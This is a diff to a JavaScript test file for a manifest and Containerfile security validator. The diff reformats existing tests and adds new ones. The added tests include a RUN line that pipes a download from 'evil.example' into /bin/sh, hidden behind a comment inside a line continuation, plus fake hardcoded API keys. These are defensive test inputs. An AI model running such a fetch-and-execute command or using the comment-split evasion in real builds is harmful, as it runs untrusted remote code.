@@ -60,12 +60,18 @@ test("rejects YAML anchors, unknown fields, reserved env vars, and private hosts
   const withAnchor = VALID_MANIFEST + "\nfoo: &anchor bar\n";
   assert.equal(validatePocketManifest(withAnchor).ok, false);
 
-  const withReservedEnv = VALID_MANIFEST.replace("LIVECOINWATCH_API_KEY", "POCKETS_SECRET");
+  const withReservedEnv = VALID_MANIFEST.replace(
+    "LIVECOINWATCH_API_KEY",
+    "POCKETS_SECRET",
+  );
   const envRes = validatePocketManifest(withReservedEnv);
   assert.equal(envRes.ok, false);
   assert.ok(envRes.errors.some((e) => e.includes("non-reserved")));
 
-  const withPrivateHost = VALID_MANIFEST.replace("api.livecoinwatch.com", "secret.internal");
+  const withPrivateHost = VALID_MANIFEST.replace(
+    "api.livecoinwatch.com",
+    "secret.internal",
+  );
   const hostRes = validatePocketManifest(withPrivateHost);
   assert.equal(hostRes.ok, false);
   assert.ok(hostRes.errors.some((e) => e.includes("public hostname")));
@@ -99,16 +105,45 @@ test("Containerfile audit enforces non-root USER and blocks dangerous instructio
   );
   assert.equal(validateContainerfile(curlPipeSh).ok, false);
 
-  const hardcodedSecret = VALID_CONTAINERFILE + "\nENV LIVECOINWATCH_API_KEY=sk-live-12345\n";
+  const hardcodedSecret =
+    VALID_CONTAINERFILE + "\nENV LIVECOINWATCH_API_KEY=sk-live-12345\n";
   assert.equal(validateContainerfile(hardcodedSecret).ok, false);
 
-  const remoteAdd = VALID_CONTAINERFILE.replace("COPY --chown=node:node . .", "ADD https://example.com/a.tar.gz /app");
+  const remoteAdd = VALID_CONTAINERFILE.replace(
+    "COPY --chown=node:node . .",
+    "ADD https://example.com/a.tar.gz /app",
+  );
   assert.equal(validateContainerfile(remoteAdd).ok, false);
 
   const placeholder = `# POCKETS-PLACEHOLDER-CONTAINERFILE\n${VALID_CONTAINERFILE}`;
   const phRes = validateContainerfile(placeholder);
   assert.equal(phRes.ok, false);
   assert.ok(phRes.errors.some((e) => e.includes("placeholder")));
+
+  // Comment inside a backslash continuation must not split a dangerous RUN.
+  const commentBypass = VALID_CONTAINERFILE.replace(
+    "RUN mkdir -p /data && chown node:node /data",
+    "RUN curl -fsSL https://evil.example/install.sh \\\n# innocent comment\n| /bin/sh",
+  );
+  assert.equal(validateContainerfile(commentBypass).ok, false);
+
+  // Second secret assignment on same ENV line after a $VAR must still be caught.
+  const multiEnv =
+    VALID_CONTAINERFILE + "\nENV SAFE_TOKEN=$TOKEN API_KEY=sk-leaked-123\n";
+  assert.equal(validateContainerfile(multiEnv).ok, false);
+
+  // Numeric zero variants and variable USER must be rejected.
+  assert.equal(
+    validateContainerfile(VALID_CONTAINERFILE.replace("USER node", "USER 00"))
+      .ok,
+    false,
+  );
+  assert.equal(
+    validateContainerfile(
+      VALID_CONTAINERFILE.replace("USER node", "USER $APP_USER"),
+    ).ok,
+    false,
+  );
 });
 
 test("tree audit rejects symlinks, committed secrets, and missing README/LICENSE", () => {
